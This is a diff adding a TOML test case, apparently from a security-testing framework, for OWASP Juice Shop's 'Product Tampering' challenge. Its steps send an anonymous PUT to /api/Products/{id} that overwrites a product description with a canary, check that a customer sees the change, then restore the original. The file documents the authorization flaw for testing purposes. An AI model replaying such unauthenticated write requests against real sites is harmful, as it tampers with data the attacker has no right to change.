@@ -1,0 +1,106 @@
+# Juice Shop "Product Tampering" (changeProductChallenge): PUT /api/Products/{id} has no access check, so
+# anyone, signed in or not, rewrites the shop's product descriptions. Cleanup puts the description back.
+format = "vf.test/1"
+
+[test]
+id = "juiceshop.j2.product-tampering"
+kind = "test"
+title = "An anonymous visitor rewrites a product's description"
+oracle_class = "state_cross_principal"
+vuln_type = "bfla"
+claim = "An anonymous visitor rewrites the description of the shop's product {product} through PUT /api/Products/{{id}}, and customers see it"
+attacker = { kind = "anonymous", principal = "anonymous" }
+victim = "{owner}"
+asset = { resource = "product", owner = "{owner}" }
+claimed = "write:product@{owner}"
+
+[params]
+owner = { type = "principal", value = "admin" }
+customer = { type = "principal", value = "alice" }
+product = { type = "string", value = "1" }
+api = { type = "door", value = "api" }
+
+[canaries]
+description = { owner = "{owner}", field = "product.description" }
+negative = { owner = "{owner}", field = "product.name.negative" }
+
+[[step]]
+id = "original"
+role = "setup"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/api/Products/{product}"
+capture = { original = "$.data.description" }
+require = { status = [200] }
+
+[[step]]
+id = "baseline"
+role = "baseline"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/api/Products/{product}"
+expect = { oracle = "record_present", fields = { id = "{product}", description = "{original}" } }
+
+# The same visitor can't add a product: the app refuses anonymous product writes on that route.
+[[step]]
+id = "anonymous-adds-a-product"
+role = "negative_attack"
+as = "anonymous"
+door = "{api}"
+method = "POST"
+path = "/api/Products"
+json = { name = "{canary:negative}", description = "{canary:negative}", price = 1, image = "undefined.png" }
+write = true
+
+[[step]]
+id = "no-such-product"
+role = "negative_control"
+as = "{customer}"
+door = "{api}"
+method = "GET"
+path = "/rest/products/search"
+query = { q = "{canary:negative}" }
+expect = { oracle = "canary_present", canary = "negative" }
+
+[[step]]
+id = "anonymous-rewrites"
+role = "attack"
+as = "anonymous"
+door = "{api}"
+method = "PUT"
+path = "/api/Products/{product}"
+json = { description = "{canary:description}" }
+write = true
+
+[[step]]
+id = "customer-sees-it"
+role = "crossing"
+as = "{customer}"
+door = "{api}"
+method = "GET"
+path = "/api/Products/{product}"
+expect = { oracle = "canary_present", canary = "description" }
+
+[[step]]
+id = "restore"
+role = "cleanup"
+as = "{owner}"
+door = "{api}"
+method = "PUT"
+path = "/api/Products/{product}"
+json = { description = "{original}" }
+write = true
+require = { status = [200] }
+
+[impact]
+level = "observed"
+confidentiality = "none"
+integrity = "low"
+availability = "none"
+subsequent = { confidentiality = "none", integrity = "none", availability = "none" }
+
+[replay]
+clean_sessions = 2
+attempts = 1
